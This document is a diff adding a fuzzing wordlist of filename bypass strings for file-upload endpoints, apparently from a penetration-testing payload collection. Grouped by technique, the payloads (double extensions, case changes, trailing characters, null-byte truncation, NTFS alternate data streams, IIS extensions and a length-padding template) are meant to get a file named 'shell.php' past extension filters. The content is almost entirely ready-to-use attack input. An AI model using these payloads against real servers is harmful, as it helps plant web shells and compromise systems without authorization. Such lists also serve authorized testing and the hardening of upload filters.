@@ -1,0 +1,50 @@
+# Extension/filename bypass strings — for fuzzing an upload endpoint once you
+# know (or suspect) extension-based filtering. Replace "shell"/"php" as needed
+# for the target stack. One payload per line; comments (#) ignored by parsers.
+
+# --- double extensions ---
+shell.php.jpg
+shell.jpg.php
+shell.php.jpeg
+shell.php.png
+shell.php.gif
+shell.php.blah123jpg
+
+# --- case manipulation ---
+shell.PhP
+shell.pHp
+shell.PHP5
+shell.PhAr
+
+# --- trailing characters/delimiters ---
+shell.php.
+shell.php/
+shell.php.\
+shell.php%20
+shell.php%09
+shell.php%0a
+shell.php%0d
+shell.php.....
+shell.
+.html
+
+# --- null byte / semicolon truncation (legacy stacks) ---
+shell.php%00.jpg
+shell.php\x00.jpg
+shell.asp;.jpg
+shell.asp%00.jpg
+
+# --- NTFS alternate data streams (Windows) ---
+shell.aspx::$DATA
+shell.php::$DATA.jpg
+shell.php:.jpg
+
+# --- non-recursive single-pass stripping bypass ---
+shell.p.phphp
+
+# --- IIS-specific extensions ---
+shell.cer
+shell.asa
+
+# --- filename-length truncation padding template (adjust N to the server's limit) ---
+# python -c 'print("A"*N + ".php" + ".png")'
